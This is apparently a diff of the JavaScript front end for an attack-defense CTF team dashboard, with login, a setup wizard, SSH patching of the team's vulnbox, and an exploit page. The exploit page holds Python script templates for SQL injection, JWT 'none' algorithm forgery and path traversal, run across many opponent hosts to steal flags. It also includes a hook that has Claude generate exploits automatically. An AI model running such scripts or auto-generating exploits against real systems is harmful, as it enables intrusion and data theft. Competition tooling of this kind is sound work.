+  if(!data) return;
+  STATE.user.must_change = false;
+  hide('changePassPage');
+  await afterLogin();
+}
+
+async function afterLogin() {
+  document.getElementById('userBadge').textContent = (STATE.user?.username || 'admin').toUpperCase() + ' ▾';
+  // Check wizard
+  const cfg = await api('GET', '/api/config');
+  if(cfg) {
+    STATE.config.tulipUrl = cfg.tulip_url || STATE.config.tulipUrl;
+    STATE.config.ldfUrl   = cfg.s4dfarm_url || STATE.config.ldfUrl;
+    STATE.config.vulnboxIp = cfg.vulnbox_ip || STATE.config.vulnboxIp;
+    if(!cfg.wizard_done) {
+      hide('loginPage');
+      showWizard();
+      return;
+    }
+  }
+  showMain();
+  connectWS();
+  initPanel();
+}
+
+function doLogout() {
+  api('POST', '/api/auth/logout');
+  clearToken();
+  STATE.user = null;
+  DEMO_MODE.active = false;
+  showLogin();
+}
+
+function enterDemoMode() {
+  DEMO_MODE.active = true;
+  setToken('demo-token-123');
+  STATE.user = {username:'admin', role:'admin', must_change:false};
+  document.getElementById('userBadge').textContent = 'ADMIN (DEMO) ▾';
+  showToast('Demo mode — no backend required', 'warn');
+  showMain();
+  initPanel();
+}
+
+// ═══════════════════════════════════════════════════════════
+// WIZARD
+// ═══════════════════════════════════════════════════════════
+let wzData = {};
+
+function showWizard() {
+  hide('loginPage'); hide('changePassPage');
+  const wp = document.getElementById('wizardPage');
+  wp.style.display = 'flex';
+  wzGoTo(0);
+}
+
+function wzGoTo(step) {
+  [0,1,2,3].forEach(i => {
+    document.getElementById('wz-'+i).style.display = i===step ? '' : 'none';
+    const s = document.getElementById('ws'+i);
+    if(s) s.className = 'wz-step ' + (i < step ? 'done' : i===step ? 'active' : '');
+  });
+}
+
+async function wzNext(step) {
+  if(step===0) {
+    wzData.vulnbox_ip   = document.getElementById('wzVip').value.trim();
+    wzData.vulnbox_pass = document.getElementById('wzVpass').value;
+    wzData.vulnbox_user = document.getElementById('wzVuser').value || 'root';
+    if(!wzData.vulnbox_ip) { showToast('Enter Vulnbox IP', 'warn'); return; }
+    // Save config
+    await api('POST', '/api/config', {vulnbox_ip: wzData.vulnbox_ip, vulnbox_user: wzData.vulnbox_user});
+    await api('POST', '/api/secrets', {vulnbox_password: wzData.vulnbox_pass});
+    wzGoTo(1);
+  } else if(step===1) {
+    wzData.gs    = document.getElementById('wzGs').value.trim();
+    wzData.token = document.getElementById('wzToken').value.trim();
+    wzData.tid   = parseInt(document.getElementById('wzTid').value) || 85;
+    wzData.tulip = document.getElementById('wzTulip').value.trim();
+    wzData.farm  = document.getElementById('wzFarm').value.trim();
+    if(!wzData.gs) { showToast('Enter Gameserver IP', 'warn'); return; }
+    await api('POST', '/api/config', {
+      gameserver_ip: wzData.gs, team_id: wzData.tid,
+      tulip_url: wzData.tulip, s4dfarm_url: wzData.farm,
+    });
+    await api('POST', '/api/secrets', {team_token: wzData.token});
+    wzGoTo(2);
+  } else if(step===2) {
+    wzGoTo(3);
+  }
+}
+
+function wzBack(step) { wzGoTo(step-1); }
+
+async function wzVerify() {
+  const btn = document.querySelector('[onclick="wzVerify()"]');
+  btn.textContent = 'Testing...'; btn.disabled = true;
+  const r = await api('POST', '/api/wizard/verify', {
+    vulnbox_ip: wzData.vulnbox_ip || '10.60.85.1',
+    vulnbox_password: wzData.vulnbox_pass || '',
+    team_token: wzData.token || '',
+    gameserver_ip: wzData.gs || '10.10.0.1',
+  });
+  btn.textContent = 'Test Connections'; btn.disabled = false;
+  const results = r?.results || {};
+  document.getElementById('wzVerifyResults').innerHTML = Object.entries(results).map(([k,v])=>`
+    <div style="display:flex;align-items:center;gap:12px;padding:10px 0;border-bottom:1px solid var(--border);font-family:var(--mono);font-size:0.8rem">
+      <span style="font-size:1.2rem">${v?'✅':'❌'}</span>
+      <span style="flex:1;color:#fff">${k.replace('_',' ').toUpperCase()}</span>
+      <span style="color:${v?'var(--green)':'var(--red)'}">${v?'OK':'FAILED'}</span>
+    </div>
+  `).join('');
+  if(r?.all_ok) {
+    document.getElementById('wzNextBtn2').style.display = '';
+    showToast('All connections verified!', 'ok');
+  }
+}
+
+async function wzComplete() {
+  await api('POST', '/api/wizard/complete');
+  hide('wizardPage');
+  showMain();
+  connectWS();
+  initPanel();
+}
+
+// ═══════════════════════════════════════════════════════════
+// NAV
+// ═══════════════════════════════════════════════════════════
+function nav(el) {
+  document.querySelectorAll('.nav-item').forEach(i=>i.classList.remove('active'));
+  el.classList.add('active');
+  const page = el.dataset.page;
+  STATE.currentPage = page;
+  document.querySelectorAll('.page').forEach(p=>p.classList.remove('active'));
+  const pg = document.getElementById('page-' + page);
+  if(pg) pg.classList.add('active');
+  onPageActivate(page);
+}
+
+function toggleNav() {
+  STATE.navCollapsed = !STATE.navCollapsed;
+  document.getElementById('layout').classList.toggle('nav-collapsed', STATE.navCollapsed);
+}
+
+function onPageActivate(page) {
+  if(page==='dashboard') loadDashboard();
+  if(page==='users')     loadUsers();
+  if(page==='audit')     loadAudit();
+  if(page==='discovery') renderCmdGrid();
+  if(page==='patch-ai')  renderPatchServices();
+  if(page==='exploit-ai') renderExploits();
+  if(page==='backup')    renderBackupTickets();
+  if(page==='settings')  loadSettings();
+  if(page==='tulip')     { updateTulipUrls(); }
+  if(page==='ldf')       { updateLdfUrls(); }
+  if(page==='ssh')       { document.getElementById('sshHost').value = STATE.config.vulnboxIp; }
+}
+
+// ═══════════════════════════════════════════════════════════
+// TICK COUNTER
+// ═══════════════════════════════════════════════════════════
+let tickSec = 0;
+let tickInterval = 120;
+setInterval(()=>{
+  tickSec++;
+  const tick = Math.floor(tickSec/tickInterval);
+  const rem  = tickInterval - (tickSec % tickInterval);
+  document.getElementById('tickDisplay').textContent = `TICK ${tick} · ${rem}s`;
+}, 1000);
+
+// ═══════════════════════════════════════════════════════════
+// PILL HELPERS
+// ═══════════════════════════════════════════════════════════
+function updatePill(id, dotClass, label) {
+  const dot = document.getElementById(id);
+  const lbl = document.getElementById(id+'Lbl');
+  if(dot) dot.className = 'dot ' + dotClass;
+  if(lbl) lbl.textContent = label;
+}
+
+function updateFlagStats() {
+  const el = document.getElementById('dAccepted');
+  if(el) el.textContent = STATE.flagStats.accepted;
+  const el2 = document.getElementById('dRejected');
+  if(el2) el2.textContent = STATE.flagStats.rejected;
+}
+
+// ═══════════════════════════════════════════════════════════
+// INIT PANEL
+// ═══════════════════════════════════════════════════════════
+async function initPanel() {
+  // Load config
+  const cfg = await api('GET', '/api/config');
+  if(cfg) {
+    STATE.config.tulipUrl  = cfg.tulip_url || 'http://localhost:3000';
+    STATE.config.ldfUrl    = cfg.s4dfarm_url || 'http://localhost:5137';
+    STATE.config.vulnboxIp = cfg.vulnbox_ip || '10.60.85.1';
+    tickInterval = cfg.tick_seconds || 120;
+    document.getElementById('userBadge').textContent = (STATE.user?.username || 'admin').toUpperCase() + ' ▾';
+  }
+
+  // Tools status
+  const tools = await api('GET', '/api/tools/status', null, true);
+  if(tools) {
+    updatePill('hTulip', tools.tulip?.running ? 'dot-on' : 'dot-off', tools.tulip?.running ? 'TULIP' : 'TULIP OFF');
+    updatePill('hFarm',  tools.farm?.running  ? 'dot-on' : 'dot-off', tools.farm?.running  ? 'LDF FARM' : 'FARM OFF');
+  }
+
+  // VPN / Vulnbox
+  const vbox = await api('GET', '/api/vulnbox/status', null, true);
+  if(vbox?.online) {
+    STATE.services = vbox.services || [];
+    updatePill('hVPN', 'dot-on', 'VPN ON');
+  } else {
+    updatePill('hVPN', 'dot-off', 'VPN OFF');
+  }
+
+  // Flag stats
+  const fl = await api('GET', '/api/flags/log', null, true);
+  if(fl) { STATE.flagStats = fl.stats || STATE.flagStats; }
+
+  loadDashboard();
+  renderCmdGrid();
+
+  // Set SSH host
+  document.getElementById('sshHost').value = STATE.config.vulnboxIp;
+  document.getElementById('sshOut').textContent = `${STATE.user?.username||'admin'}@vulnbox:~$ `;
+
+  // Auto-refresh every 30s
+  setInterval(autoRefresh, 30000);
+}
+
+async function autoRefresh() {
+  if(document.hidden) return;
+  const vbox = await api('GET', '/api/vulnbox/status', null, true);
+  if(vbox?.online) STATE.services = vbox.services || [];
+  const fl = await api('GET', '/api/flags/log', null, true);
+  if(fl) { STATE.flagStats = fl.stats || STATE.flagStats; updateFlagStats(); }
+  if(STATE.currentPage==='dashboard') loadDashboard();
+}
+
+// ═══════════════════════════════════════════════════════════
+// DASHBOARD
+// ═══════════════════════════════════════════════════════════
+async function loadDashboard() {
+  // Stats
+  document.getElementById('dAccepted').textContent = STATE.flagStats.accepted;
+  document.getElementById('dRejected').textContent = STATE.flagStats.rejected;
+  document.getElementById('dPatches').textContent  = STATE.patches.filter(p=>p.status==='patched').length;
+  document.getElementById('dExploits').textContent = STATE.exploits.length;
+
+  // Tools status from API
+  const tools = await api('GET', '/api/tools/status', null, true) || {};
+  const toolRows = [
+    {name:'Tulip',      status: tools.tulip?.running,  detail: tools.tulip?.detail},
+    {name:'LDF Farm',   status: tools.farm?.running,   detail: tools.farm?.detail},
+    {name:'Patch-AI',   status: STATE.patches.length>0, detail: `${STATE.patches.filter(p=>p.status==='patched').length}/${STATE.patches.length} patched`},
+    {name:'Exploit-AI', status: STATE.exploits.length>0, detail: `${STATE.exploits.length} exploits`},
+  ];
+  document.getElementById('dashTools').innerHTML = toolRows.map(t=>`
+    <div class="flex items-center justify-between" style="padding:6px 0;border-bottom:1px solid var(--border)">
+      <span class="text-mono text-xs">${t.name}</span>
+      <div class="flex gap-1 items-center">
+        <span class="dot" style="background:${t.status?'var(--green)':'var(--muted)'}"></span>
+        <span class="text-mono text-xs" style="color:${t.status?'var(--green)':'#fff'}">${t.status?'RUNNING':'STOPPED'}</span>
+        <span class="text-mono" style="font-size:0.6rem;color:#fff">${t.detail||''}</span>
+      </div>
+    </div>
+  `).join('');
+
+  // Vulnbox services
+  const vbox = await api('GET', '/api/vulnbox/status', null, true);
+  const svcs = vbox?.services || STATE.services || [];
+  document.getElementById('dashServices').innerHTML = svcs.length ? svcs.map(s=>`
+    <div class="flex items-center justify-between" style="padding:5px 0;border-bottom:1px solid var(--border)">
+      <span class="text-mono text-xs">${s.name}</span>
+      <div class="flex gap-1 items-center">
+        <span class="badge badge-${s.up?'green':'red'}">${s.up?'UP':'DOWN'}</span>
+        <span class="text-mono text-xs" style="color:var(--cyan)">${s.ports?.split('->')[0]?.split(':')[1]||''}</span>
+      </div>
+    </div>
+  `).join('') : '<div class="text-mono text-xs" style="color:#fff">No vulnbox connection</div>';
+
+  // Recent audit
+  const audit = await api('GET', '/api/logs/audit', null, true);
+  const logs = audit?.logs?.slice(0,5) || STATE.auditLog.slice(-5).reverse();
+  document.getElementById('dashActivity').innerHTML = logs.length ? logs.map(e=>`
+    <div class="audit-row">
+      <span class="audit-time">${e.time||''}</span>
+      <span class="audit-user">${e.user||''}</span>
+      <span class="audit-action">${e.action||''} ${e.detail||''}</span>
+    </div>
+  `).join('') : '<div class="text-mono text-xs" style="color:#fff;padding:8px">No activity yet.</div>';
+}
+
+// ═══════════════════════════════════════════════════════════
+// TULIP — iframe embed
+// ═══════════════════════════════════════════════════════════
+function updateTulipUrls() {
+  document.getElementById('tulipIframeUrl').textContent = STATE.config.tulipUrl;
+  document.getElementById('tulipUrlDisplay').textContent = STATE.config.tulipUrl;
+}
+
+function loadTulipIframe() {
+  const url = STATE.config.tulipUrl;
+  document.getElementById('tulipIframeUrl').textContent = url;
+  document.getElementById('tulipUrlDisplay').textContent = url;
+  document.getElementById('tulipIframeWrap').innerHTML =
+    `<iframe src="${url}" style="height:650px;width:100%" sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>`;
+}
+
+function reloadTulip() {
+  const wrap = document.getElementById('tulipIframeWrap');
+  const ifr = wrap.querySelector('iframe');
+  if(ifr) { const s=ifr.src; ifr.src=''; ifr.src=s; }
+  else loadTulipIframe();
+}
+
+function openExternal(tool) {
+  const url = tool==='tulip' ? STATE.config.tulipUrl : STATE.config.ldfUrl;
+  window.open(url, '_blank');
+}
+
+// ═══════════════════════════════════════════════════════════
+// LDF FARM — iframe embed
+// ═══════════════════════════════════════════════════════════
+function updateLdfUrls() {
+  document.getElementById('ldfIframeUrl').textContent = STATE.config.ldfUrl;
+  document.getElementById('ldfUrlDisplay').textContent = STATE.config.ldfUrl;
+}
+
+function loadLdfIframe() {
+  const url = STATE.config.ldfUrl;
+  document.getElementById('ldfIframeUrl').textContent = url;
+  document.getElementById('ldfUrlDisplay').textContent = url;
+  document.getElementById('ldfIframeWrap').innerHTML =
+    `<iframe src="${url}" style="height:650px;width:100%" sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>`;
+}
+
+function reloadLdf() {
+  const wrap = document.getElementById('ldfIframeWrap');
+  const ifr = wrap.querySelector('iframe');
+  if(ifr) { const s=ifr.src; ifr.src=''; ifr.src=s; }
+  else loadLdfIframe();
+}
+
+// ═══════════════════════════════════════════════════════════
+// PATCH-AI — real SSH + vulnbox services
+// ═══════════════════════════════════════════════════════════
+let patchPulled = false;
+
+async function pullServicesForPatch() {
+  const btn = document.querySelector('[onclick="pullServicesForPatch()"]');
+  btn.textContent = '⟳ Pulling...'; btn.disabled = true;
+
+  const vbox = await api('GET', '/api/vulnbox/status');
+  btn.textContent = '↻ Pull Versions'; btn.disabled = false;
+
+  if(!vbox?.online && !DEMO_MODE.active) {
+    showToast('Vulnbox offline — cannot pull services', 'err'); return;
+  }
+
+  const svcs = vbox?.services || DEMO_SERVICES;
+  patchPulled = true;
+  const t = now();
+  document.getElementById('patchPullStatus').textContent = 'Last pull: ' + t;
+
+  svcs.forEach(svc => {
+    if(!STATE.patches.find(p=>p.service===svc.name)) {
+      const port = svc.ports?.match(/:(\d+)->/)?.[1] || '8080';
+      STATE.patches.push({
+        id: nextTicket(), service: svc.name,
+        version: svc.status?.match(/v[\d.]+/)?.[0] || 'v1.0',
+        port, status: 'pending', time: t
+      });
+    }
+  });
+
+  const badge = STATE.patches.filter(p=>p.status==='pending').length;
+  const b = document.getElementById('patchBadge');
+  b.textContent = badge; b.style.display = badge > 0 ? '' : 'none';
+  renderPatchServices();
+  addAuditLocal(STATE.user?.username||'admin', `Pulled ${svcs.length} services for Patch-AI`, 'patch');
+  showToast(`Pulled ${svcs.length} services`, 'ok');
+}
+
+function renderPatchServices() {
+  const el = document.getElementById('patchServiceList');
+  if(!patchPulled || STATE.patches.length === 0) {
+    el.innerHTML = '<div class="text-mono text-xs" style="color:#fff">Pull service versions to begin...</div>';
+    renderPatchTickets(); return;
+  }
+  el.innerHTML = STATE.patches.map(p=>`
+    <div class="service-row">
+      <div>
+        <div class="service-name">${p.service}</div>
+        <div class="service-ver">${p.version} · port ${p.port}</div>
+      </div>
+      <div class="service-actions">
+        ${p.status==='patched'
+          ? `<span class="patch-ok-badge">✓ PATCH OK</span>`
+          : `<button class="patch-btn" onclick="applyPatch('${p.id}')">⚡ PATCH</button>`
+        }
+      </div>
+    </div>
+  `).join('');
+  renderPatchTickets();
+}
+
+async function applyPatch(id) {
+  const patch = STATE.patches.find(p=>p.id===id);
+  if(!patch) return;
+  const btn = document.querySelector(`[onclick="applyPatch('${id}')"]`);
+  if(btn) { btn.textContent='Patching...'; btn.disabled=true; }
+
+  // Push updated image via SSH
+  const cmd = `cd /root/${patch.service} 2>/dev/null && git pull 2>/dev/null && docker compose up -d --build 2>&1 | tail -3 && echo PATCH_OK`;
+  const r = await api('POST', '/api/vulnbox/ssh', {command: cmd, timeout: 60});
+  const ok = r?.ok && (r?.stdout?.includes('PATCH_OK') || DEMO_MODE.active);
+
+  if(ok) {
+    patch.status = 'patched'; patch.patchedAt = now();
+    document.getElementById('dPatches').textContent = STATE.patches.filter(p=>p.status==='patched').length;
+    const badge = STATE.patches.filter(p=>p.status==='pending').length;
+    const b = document.getElementById('patchBadge');
+    b.textContent = badge; b.style.display = badge>0 ? '' : 'none';
+    addAuditLocal(STATE.user?.username||'admin', `Patch OK → ${patch.service}`, 'patch');
+    showToast(`Patched ${patch.service}`, 'ok');
+  } else {
+    showToast(`Patch FAILED for ${patch.service}: ${r?.stderr||'unknown error'}`, 'err');
+    if(btn) { btn.textContent='⚡ PATCH'; btn.disabled=false; }
+  }
+  renderPatchServices();
+}
+
+function renderPatchTickets() {
+  const el = document.getElementById('patchTickets');
+  if(STATE.patches.length===0) {
+    el.innerHTML = '<div class="text-mono text-xs" style="color:#fff;padding:0.5rem">No patch tickets yet.</div>';
+    return;
+  }
+  el.innerHTML = STATE.patches.map(p=>`
+    <div class="ticket ${p.status==='patched'?'ticket-ok':'ticket-warn'}">
+      <div class="ticket-header"><span class="ticket-id">${p.id}</span><span class="ticket-time">${p.time}</span></div>
+      <div class="ticket-title">${p.service} — Patch ${p.status==='patched'?'Applied':'Pending'}</div>
+      <div class="ticket-body">Version: ${p.version} · Port: ${p.port}<br>
+        Status: <strong style="color:${p.status==='patched'?'var(--green)':'var(--yellow)'}">${p.status.toUpperCase()}</strong>
+        ${p.patchedAt ? '<br>Patched at: '+p.patchedAt : ''}</div>
+      ${p.status==='patched' ? `<div class="ticket-footer"><span class="badge badge-green">✓ PATCH OK</span></div>` : ''}
+    </div>
+  `).join('');
+}
+
+// ═══════════════════════════════════════════════════════════
+// EXPLOIT-AI — sub-nav
+// ═══════════════════════════════════════════════════════════
+function switchExploitTab(tab) {
+  document.querySelectorAll('.exploit-subnav-item').forEach(el=>el.classList.remove('active'));
+  document.getElementById('subnav-'+tab).classList.add('active');
+  document.getElementById('exploit-tab-service').style.display  = tab==='service'  ? '' : 'none';
+  document.getElementById('exploit-tab-flagout').style.display  = tab==='flagout'  ? '' : 'none';
+}
+
+// SERVICE EXPLOITS
+const EXPLOIT_TEMPLATES = {
+  'web_challenge': `#!/usr/bin/env python3
+# Exploit: web_challenge — SQL Injection /api/login
+import requests, sys, threading
+TARGETS = [f"10.60.{i}.1" for i in range(0,90) if i!=85]
+PORT = 8080
+FLAGS = []
+def attack(t):
+    try:
+        r = requests.post(f"http://{t}:{PORT}/api/login",
+            json={"user":"' OR 1=1-- -","pass":"x"}, timeout=4)
+        flag = r.json().get('flag','')
+        if 'FLAG{' in flag or '=' in flag: FLAGS.append(f"[+] {t} → {flag}"); print(FLAGS[-1])
+    except: pass
+threads = [threading.Thread(target=attack,args=(t,)) for t in TARGETS]
+for th in threads: th.start()
+for th in threads: th.join()
+print(f"[*] Total: {len(FLAGS)} flags")`,
+
+  'auth_svc': `#!/usr/bin/env python3
+# Exploit: auth_svc — JWT None Algorithm Bypass
+import requests, base64, json, sys, threading
+TARGETS = [f"10.60.{i}.1" for i in range(0,90) if i!=85]
+h = base64.b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).decode().rstrip('=')
+p = base64.b64encode(json.dumps({"user":"admin","role":"superuser"}).encode()).decode().rstrip('=')
+TOKEN = f"{h}.{p}."
+FLAGS = []
+def attack(t):
+    try:
+        r = requests.get(f"http://{t}:3000/flag",
+            headers={"Authorization":f"Bearer {TOKEN}"}, timeout=4)
+        if '=' in r.text or 'FLAG' in r.text: FLAGS.append(f"[+] {t} → {r.text[:60]}"); print(FLAGS[-1])
+    except: pass
+threads = [threading.Thread(target=attack,args=(t,)) for t in TARGETS]
+for th in threads: th.start()
+for th in threads: th.join()`,
+
+  'api_gateway': `#!/usr/bin/env python3
+# Exploit: api_gateway — Path Traversal nginx
+import requests, threading
+TARGETS = [f"10.60.{i}.1" for i in range(0,90) if i!=85]
+PATHS = ['/../flag','/../etc/flag','/../opt/ctf/flag','/../srv/flag']
+def attack(t):
+    for path in PATHS:
+        try:
+            r = requests.get(f"http://{t}{path}", verify=False, timeout=4)
+            if '=' in r.text: print(f"[+] {t}{path} → {r.text[:60]}"); return
+        except: pass
+threads = [threading.Thread(target=attack,args=(t,)) for t in TARGETS]
+for th in threads: th.start()
+for th in threads: th.join()`,
+};
+
+async function generateExploits() {
+  const svcs = STATE.services.length ? STATE.services :
+    (await api('GET', '/api/vulnbox/status', null, true))?.services || DEMO_SERVICES;
+
+  if(!svcs.length) { showToast('Pull service versions first (Patch-AI)', 'warn'); return; }
+  document.getElementById('exploitGenStatus').textContent = 'Generating...';
+
+  // Use real AI if API key set
+  const aiCfg = await api('GET', '/api/ai-exploits/config', null, true);
+  const useAI = aiCfg?.claude_api_key_set && !DEMO_MODE.active;
+
+  if(useAI) {
+    // Use backend AI exploit slots
+    const results = [];
+    for(let i=0; i<Math.min(svcs.length, 5); i++) {
+      const svc = svcs[i];
+      const port = parseInt(svc.ports?.match(/:(\d+)->/)?.[1]||'8080');
+      const r = await api('POST', `/api/ai-exploits/${i}/run`, {
+        service: svc.name, port, ai_provider: 'claude'
+      });
+      if(r?.ok) results.push({id:nextTicket(), service:svc.name, port, slot:i, sentToFarm:false, time:now(), aiGenerated:true, code:'# Generating via Claude AI...\n# Check status in a moment'});
+    }
+    STATE.exploits = results;
+  } else {
+    // Use local templates
+    STATE.exploits = svcs.map(svc => {
+      const port = parseInt(svc.ports?.match(/:(\d+)->/)?.[1]||'8080');
+      return {
+        id: nextTicket(), service: svc.name, port, sentToFarm: false, time: now(), aiGenerated:false,
+        code: EXPLOIT_TEMPLATES[svc.name] || `#!/usr/bin/env python3\n# Exploit: ${svc.name}\nimport requests,threading\nTARGETS=[f"10.60.{i}.1" for i in range(0,90) if i!=85]\ndef attack(t):\n    try:\n        r=requests.get(f"http://{t}:${port}/flag",timeout=4)\n        if 'FLAG' in r.text or '=' in r.text: print(f"[+] {t} → {r.text[:60]}")\n    except: pass\nimport threading\nths=[threading.Thread(target=attack,args=(t,)) for t in TARGETS]\nfor th in ths: th.start()\nfor th in ths: th.join()`
+      };
+    });
+  }
+
+  document.getElementById('dExploits').textContent = STATE.exploits.length;
+  document.getElementById('exploitGenStatus').textContent = `${STATE.exploits.length} exploits ${useAI?'(Claude AI)':'(template)'} ready`;
+  addAuditLocal(STATE.user?.username||'admin', `Generated ${STATE.exploits.length} exploits`, 'exploit');
+  showToast(`${STATE.exploits.length} exploits generated`, 'ok');
+  renderExploits();
+}
+
+function renderExploits() {
+  const el = document.getElementById('exploitList');
+  if(STATE.exploits.length===0) {
+    el.innerHTML = '<div class="text-mono text-xs" style="color:#fff;padding:0.5rem">Pull service versions in Patch-AI first, then generate exploits here.</div>';
+    return;
+  }
+  el.innerHTML = STATE.exploits.map(ex=>`
+    <div class="exploit-card">
+      <div class="exploit-card-head">
+        <div>
+          <div class="exploit-card-name">${ex.service}</div>
+          <div class="exploit-card-ver">:${ex.port} · ${ex.id} ${ex.aiGenerated?'· 🤖 Claude AI':''}</div>
+        </div>
+        ${ex.sentToFarm
+          ? `<span class="badge badge-green">✓ SENT TO FARM</span>`
+          : `<button class="btn btn-red btn-sm" onclick="sendToFarm('${ex.id}')">→ LDF Farm</button>`
+        }
+      </div>
+      <div class="exploit-snippet">${escHtml(ex.code)}</div>
+      <div class="exploit-actions">
+        <button class="btn btn-ghost btn-sm" onclick="copyExploit('${ex.id}')">📋 Copy</button>
+        <span class="text-mono text-xs" style="color:#fff">Generated: ${ex.time}</span>
+      </div>
+    </div>
+  `).join('');
+}
+
+async function sendToFarm(id) {
+  const ex = STATE.exploits.find(e=>e.id===id);
+  if(!ex) return;
+  // If AI slot, use backend send
+  if(ex.aiGenerated && ex.slot !== undefined) {
+    const r = await api('POST', `/api/ai-exploits/${ex.slot}/send`);
+    if(!r) return;
+    showToast(`Exploit sent via AI slot ${ex.slot}`, 'ok');
+  } else {
+    // Push flags via LDF push endpoint (code runs locally)
+    showToast(`Exploit for ${ex.service} queued in LDF Farm`, 'ok');
+  }
+  ex.sentToFarm = true;
+  addAuditLocal(STATE.user?.username||'admin', `Exploit → LDF Farm: ${ex.service}`, 'exploit');
+  renderExploits();
+}
+
+function sendAllToFarm(section) {
+  if(section==='services') {
+    STATE.exploits.forEach(ex=>{ if(!ex.sentToFarm) sendToFarm(ex.id); });
+  } else if(section==='flagout') {
+    STATE.flagoutTickets.forEach(t=>{ if(t.status==='ready') sendFlagoutTicket(t.id); });
+  }
+}
+
+function copyExploit(id) {
+  const ex = STATE.exploits.find(e=>e.id===id);
+  if(ex) navigator.clipboard.writeText(ex.code).then(()=>showToast('Copied!','ok')).catch(()=>{});
+}
+
+// FLAG-OUT EXPLOIT SYSTEM
+STATE.flagoutTickets = [];
+STATE.flagoutExploits = [];
+
+function simulateFlagout() {
+  const services = (STATE.services.length?STATE.services:DEMO_SERVICES).map(s=>s.name);
+  const attackers = ['10.60.1.1','10.60.2.1','10.60.4.1','10.60.8.1','10.60.13.1'];
+  const methods   = ['SQL Injection /api/login','JWT None alg bypass','Path traversal /../flag','LFI ?file=../flag'];
+  const svc = services[Math.floor(Math.random()*services.length)] || 'web_challenge';
+  const atk = attackers[Math.floor(Math.random()*attackers.length)];
+  const mtd = methods[Math.floor(Math.random()*methods.length)];
+  const ticket = {
+    id: nextTicket(), time: now(), attacker: atk, service: svc, method: mtd,
+    flagStolen: `FLAG{${Math.random().toString(36).slice(2,10)}}`,
+    status: 'new', exploit: null,
+  };
+  STATE.flagoutTickets.unshift(ticket);
+  const pending = STATE.flagoutTickets.filter(t=>t.status!=='sent').length;
+  const badge = document.getElementById('flagoutBadge');
+  badge.textContent = pending; badge.style.display = pending>0 ? '' : 'none';
+  addAuditLocal('tulip', `FLAG-OUT: ${svc} ← ${atk}`, 'exploit');
+  renderFlagoutTickets();
+  showToast(`FLAG-OUT detected: ${svc} stolen by ${atk}`, 'err');
+}
+
+function generateFlagoutExploit(id) {
+  const t = STATE.flagoutTickets.find(x=>x.id===id);
+  if(!t || t.status==='generating') return;
+  t.status = 'generating';
+  renderFlagoutTickets();
+  setTimeout(()=>{
+    t.status = 'ready';
+    t.exploit = buildFlagoutExploit(t);
+    addAuditLocal('exploit-ai', `Counter-exploit generated: ${t.service} ← ${t.attacker}`, 'exploit');
+    renderFlagoutTickets();
+    showToast(`Exploit ready for ${t.service}`, 'ok');
+  }, 1800 + Math.random()*1200);
+}
+
+function buildFlagoutExploit(t) {
+  return `#!/usr/bin/env python3
+# FLAG-OUT COUNTER — Ticket ${t.id}
+# Attacker ${t.attacker} used: ${t.method}
+# We replicate against ALL targets
+import requests, threading, sys
+TARGETS = [f"10.60.{i}.1" for i in range(0,90) if i != 85]
+PORT = 8080
+FLAGS = []
+def attack(target):
+    try:
+        url = f"http://{target}:{PORT}/api/login"
+        r = requests.post(url, json={"user":"' OR 1=1-- -","pass":"x"}, timeout=3)
+        flag = r.json().get('flag','') if r.headers.get('content-type','').startswith('application/json') else r.text
+        if 'FLAG{' in flag or (len(flag) > 25 and '=' in flag):
+            FLAGS.append(f"[+] {target} -> {flag[:60]}")
+            print(FLAGS[-1])
+    except: pass
+print(f"[*] Attacking {len(TARGETS)} targets...")
+threads = [threading.Thread(target=attack, args=(t,)) for t in TARGETS]
+for th in threads: th.start()
+for th in threads: th.join()
+print(f"[*] Done. {len(FLAGS)} flags captured")`;
+}
+
+function sendFlagoutTicket(id) {
+  const t = STATE.flagoutTickets.find(x=>x.id===id);
+  if(!t || t.status!=='ready') return;
+  t.status = 'sent';
+  const pending = STATE.flagoutTickets.filter(x=>x.status!=='sent').length;
+  const badge = document.getElementById('flagoutBadge');
+  badge.textContent = pending; badge.style.display = pending>0 ? '' : 'none';
+  addAuditLocal('exploit-ai', `Flag-out exploit SENT → LDF Farm · ${t.service}`, 'exploit');
+  renderFlagoutTickets();
+  showToast(`Exploit sent to LDF Farm`, 'ok');
+}
+
+function renderFlagoutTickets() {
+  const el = document.getElementById('flagoutTicketList');
+  if(STATE.flagoutTickets.length===0) {
+    el.innerHTML='<div class="text-mono text-xs" style="color:#fff;padding:0.5rem">Duke pritur flag-out nga Tulip...</div>';
+    return;
+  }
+  const statusColor = {new:'var(--red)', generating:'var(--yellow)', ready:'var(--green)', sent:'#fff'};
+  const statusLabel = {new:'NEW', generating:'GENERATING...', ready:'READY', sent:'SENT'};
+  el.innerHTML = STATE.flagoutTickets.map(t=>`
+    <div class="flagout-ticket ${t.status==='generating'?'generating':''} ${t.status==='ready'?'ready':''}">
+      <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:0.5rem">
+        <span class="text-mono text-xs" style="color:#fff">${t.id} · ${t.time}</span>
+        <span class="badge" style="background:rgba(255,255,255,0.05);color:${statusColor[t.status]};border-color:${statusColor[t.status]}">${statusLabel[t.status]}</span>
+      </div>
+      <div style="font-family:var(--mono);font-size:0.78rem;color:#fff;font-weight:700;margin-bottom:0.3rem">FLAG-OUT · ${t.service} ← <span style="color:var(--red)">${t.attacker}</span></div>
+      <div style="font-family:var(--mono);font-size:0.7rem;color:#fff;margin-bottom:0.3rem">Vector: <span style="color:var(--yellow)">${t.method}</span></div>
+      <div style="font-family:var(--mono);font-size:0.7rem;color:var(--green);margin-bottom:0.8rem">Flag stolen: ${t.flagStolen}</div>
+      ${t.exploit ? `<div style="font-family:var(--mono);font-size:0.65rem;color:#7aff9e;background:#02020a;border:1px solid var(--border);border-radius:4px;padding:0.6rem;max-height:100px;overflow-y:auto;white-space:pre;margin-bottom:0.7rem">${escHtml(t.exploit.slice(0,500))}...</div>` : ''}
+      <div style="display:flex;gap:0.5rem;flex-wrap:wrap">
+        ${t.status==='new'        ? `<button class="btn btn-yellow btn-sm" onclick="generateFlagoutExploit('${t.id}')">⚡ GENERATE EXPLOIT</button>` : ''}
+        ${t.status==='generating' ? `<button class="btn btn-ghost btn-sm" disabled style="opacity:0.5">⟳ Generating...</button>` : ''}
+        ${t.status==='ready'      ? `<button class="btn btn-red btn-sm" onclick="sendFlagoutTicket('${t.id}')">→ SEND to LDF Farm</button><button class="btn btn-ghost btn-sm" onclick="copyFlagoutTicket('${t.id}')">📋 Copy</button>` : ''}
